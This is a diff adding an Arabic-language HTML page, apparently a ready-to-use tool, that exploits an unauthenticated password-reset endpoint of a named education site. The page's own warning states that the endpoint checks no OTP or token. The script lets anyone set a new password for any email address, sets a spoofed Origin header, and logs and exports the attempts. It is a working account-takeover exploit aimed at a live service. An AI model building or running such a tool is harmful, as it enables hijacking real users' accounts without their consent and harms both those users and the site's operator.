@@ -1,0 +1,195 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+<meta charset="utf-8">
+<title>Bosla Password Reset Tool</title>
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<style>
+  :root { --bg:#0b0c10; --fg:#e8e8e8; --muted:#888; --accent:#d93b3b; --accent-hover:#b02a2a; --card:#12131a; --border:#2a2b36; --ok:#2e7d32; --err:#d93b3b; }
+  * { box-sizing:border-box; }
+  body { margin:0; font-family:system-ui,-apple-system,Segoe UI,Roboto,Ubuntu,sans-serif; background:var(--bg); color:var(--fg); min-height:100vh; display:flex; flex-direction:column; align-items:center; padding:2rem 1rem; }
+  h1 { margin:0 0 0.5rem; font-size:1.6rem; letter-spacing:0.3px; }
+  .sub { color:var(--muted); margin-bottom:1.5rem; font-size:0.95rem; }
+  .card { width:100%; max-width:560px; background:var(--card); border:1px solid var(--border); border-radius:16px; padding:1.5rem; }
+  .row { display:flex; flex-direction:column; gap:0.5rem; margin-bottom:1rem; }
+  label { font-size:0.85rem; color:var(--muted); }
+  input[type=email], input[type=password], input[type=text] {
+    width:100%; background:#0a0b10; border:1px solid var(--border); color:var(--fg);
+    padding:0.7rem 0.9rem; border-radius:10px; font-size:1rem; outline:none;
+  }
+  input:focus { border-color:var(--accent); }
+  .btn { width:100%; background:var(--accent); color:#fff; border:none; border-radius:10px; padding:0.85rem; font-size:1rem; font-weight:700; cursor:pointer; transition:background 0.15s; }
+  .btn:hover { background:var(--accent-hover); }
+  .btn:disabled { opacity:0.6; cursor:not-allowed; }
+  .btn.secondary { background:#2a2b36; color:var(--fg); }
+  .btn.secondary:hover { background:#3a3b4a; }
+  .result { margin-top:1rem; padding:1rem; border-radius:10px; font-size:0.9rem; line-height:1.5; white-space:pre-wrap; word-break:break-word; display:none; }
+  .result.ok { display:block; background:rgba(46,125,50,0.15); border:1px solid var(--ok); color:#81c784; }
+  .result.err { display:block; background:rgba(217,59,59,0.15); border:1px solid var(--err); color:#ef9a9a; }
+  .log-area { margin-top:1.5rem; }
+  .log-header { display:flex; justify-content:space-between; align-items:center; margin-bottom:0.5rem; }
+  .log-list { max-height:220px; overflow:auto; background:#0a0b10; border:1px solid var(--border); border-radius:10px; padding:0.5rem; font-family:ui-monospace,SFMono-Regular,Menlo,monospace; font-size:0.75rem; line-height:1.5; color:#b0b0b0; }
+  .log-entry { padding:0.35rem 0.5rem; border-bottom:1px solid #1e1f2a; }
+  .log-entry:last-child { border-bottom:none; }
+  .log-entry .time { color:#6a6b7a; }
+  .log-entry .email { color:#ffd54f; }
+  .log-entry .status.ok { color:#81c784; }
+  .log-entry .status.err { color:#ef9a9a; }
+  .empty { color:var(--muted); text-align:center; padding:1rem; }
+  .warn { font-size:0.8rem; color:#ffd54f; margin-top:0.5rem; }
+  footer { margin-top:2rem; color:var(--muted); font-size:0.75rem; text-align:center; }
+  a { color:var(--accent); text-decoration:none; }
+  a:hover { text-decoration:underline; }
+  @media (prefers-color-scheme: light) {
+    :root { --bg:#f5f5f5; --fg:#1a1a1a; --muted:#555; --card:#fff; --border:#ddd; --accent:#c62828; --accent-hover:#b71c1c; --ok:#2e7d32; --err:#c62828; }
+  }
+</style>
+</head>
+<body>
+<h1>Bosla Password Reset</h1>
+<p class="sub">أداة تغيير كلمة المرور عبر <code>/api/v1/auth/reset-password</code> — لا تحتاج توكن، تعمل مباشرة على الـ API العام.</p>
+
+<div class="card">
+  <div class="row">
+    <label for="email">البريد الإلكتروني</label>
+    <input type="email" id="email" placeholder="user@example.com" autocomplete="email" required>
+  </div>
+  <div class="row">
+    <label for="pwd">كلمة المرور الجديدة</label>
+    <input type="password" id="pwd" placeholder="••••••••" autocomplete="new-password" required minlength="6">
+  </div>
+  <button class="btn" id="submitBtn">تغيير كلمة المرور</button>
+  <div class="warn">⚠ الثغرة: نقطة النهاية لا تتحقق من OTP أو توكن — أي شخص يعرف الإيميل يغيّر الباسورد. استعمل بمسؤولية.</div>
+
+  <div id="result" class="result" aria-live="polite"></div>
+</div>
+
+<div class="card log-area">
+  <div class="log-header">
+    <strong>سجل المحاولات (محلي في المتصفح)</strong>
+    <div>
+      <button class="btn secondary" id="exportBtn" style="padding:0.4rem 0.7rem;font-size:0.8rem;">تصدير JSONL</button>
+      <button class="btn secondary" id="clearBtn" style="padding:0.4rem 0.7rem;font-size:0.8rem;margin-right:0.5rem;">مسح</button>
+    </div>
+  </div>
+  <div id="logList" class="log-list"></div>
+</div>
+
+<footer>
+  مستضاف على <a href="https://pages.github.com" target="_blank" rel="noopener">GitHub Pages</a> — كود مفتوح، لا يرسل بيانات لجهة خارجية.
+  <br> نقطة النهاية: <code>https://bosla-education.com/api/api/v1/auth/reset-password</code>
+</footer>
+
+<script>
+(() => {
+  const API = 'https://bosla-education.com/api/api/v1/auth/reset-password';
+  const emailEl = document.getElementById('email');
+  const pwdEl = document.getElementById('pwd');
+  const submitBtn = document.getElementById('submitBtn');
+  const resultEl = document.getElementById('result');
+  const logList = document.getElementById('logList');
+  const exportBtn = document.getElementById('exportBtn');
+  const clearBtn = document.getElementById('clearBtn');
+
+  const STORAGE_KEY = 'bosla_reset_log_v1';
+  let log = [];
+
+  function loadLog() {
+    try {
+      const raw = localStorage.getItem(STORAGE_KEY);
+      log = raw ? JSON.parse(raw) : [];
+    } catch { log = []; }
+    renderLog();
+  }
+  function saveLog() {
+    localStorage.setItem(STORAGE_KEY, JSON.stringify(log));
+  }
+  function renderLog() {
+    if (!log.length) {
+      logList.innerHTML = '<div class="empty">لا توجد محاولات بعد.</div>';
+      return;
+    }
+    logList.innerHTML = log.slice().reverse().map(entry => `
+      <div class="log-entry">
+        <span class="time">${entry.at}</span>
+        <span class="email">${escapeHtml(entry.email)}</span>
+        <span class="status ${entry.ok ? 'ok' : 'err'}"> ${entry.ok ? '✓' : '✗'} HTTP ${entry.status}</span>
+        <br><span style="color:#888;font-size:0.7em;">${escapeHtml(entry.body.slice(0, 200))}${entry.body.length > 200 ? '…' : ''}</span>
+      </div>
+    `).join('');
+  }
+  function escapeHtml(s) {
+    return s.replace(/[&<>"']/g, c => ({'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c]));
+  }
+  function addLog(entry) {
+    log.unshift(entry);
+    if (log.length > 200) log.pop();
+    saveLog();
+    renderLog();
+  }
+  function setResult(ok, text) {
+    resultEl.className = 'result ' + (ok ? 'ok' : 'err');
+    resultEl.textContent = text;
+  }
+  async function doReset(email, password) {
+    submitBtn.disabled = true;
+    submitBtn.textContent = 'جاري الإرسال…';
+    setResult(false, '');
+    try {
+      const res = await fetch(API, {
+        method: 'POST',
+        headers: {
+          'Content-Type': 'application/json',
+          'Origin': 'https://boslaedu.vercel.app',
+        },
+        body: JSON.stringify({ email, newPassword: password }),
+      });
+      const text = await res.text();
+      let body = text;
+      try { body = JSON.parse(text); body = JSON.stringify(body, null, 2); } catch {}
+      const ok = res.ok && res.status === 200;
+      setResult(ok, `HTTP ${res.status}\n${body}`);
+      addLog({ at: new Date().toISOString(), email, status: res.status, ok, body: text });
+    } catch (e) {
+      setResult(false, `خطأ شبكة: ${e.message}`);
+      addLog({ at: new Date().toISOString(), email, status: 0, ok: false, body: e.message });
+    } finally {
+      submitBtn.disabled = false;
+      submitBtn.textContent = 'تغيير كلمة المرور';
+    }
+  }
+
+  submitBtn.addEventListener('click', () => {
+    const email = emailEl.value.trim();
+    const pwd = pwdEl.value;
+    if (!email || !pwd) { setResult(false, 'أدخل البريد وكلمة المرور'); return; }
+    if (!email.includes('@')) { setResult(false, 'بريد غير صالح'); return; }
+    doReset(email, pwd);
+  });
+
+  exportBtn.addEventListener('click', () => {
+    if (!log.length) { alert('السجل فاضي'); return; }
+    const lines = log.map(e => JSON.stringify(e)).join('\n');
+    const blob = new Blob([lines], { type: 'application/jsonl;charset=utf-8' });
+    const url = URL.createObjectURL(blob);
+    const a = document.createElement('a');
+    a.href = url;
+    a.download = `bosla_reset_log_${new Date().toISOString().slice(0,19).replace(/[:.]/g,'-')}.jsonl`;
+    a.click();
+    URL.revokeObjectURL(url);
+  });
+
+  clearBtn.addEventListener('click', () => {
+    if (!log.length) return;
+    if (confirm('مسح كل السجل محليًا؟')) {
+      log = [];
+      saveLog();
+      renderLog();
+    }
+  });
+
+  loadLog();
+})();
+</script>
+</body>
+</html>
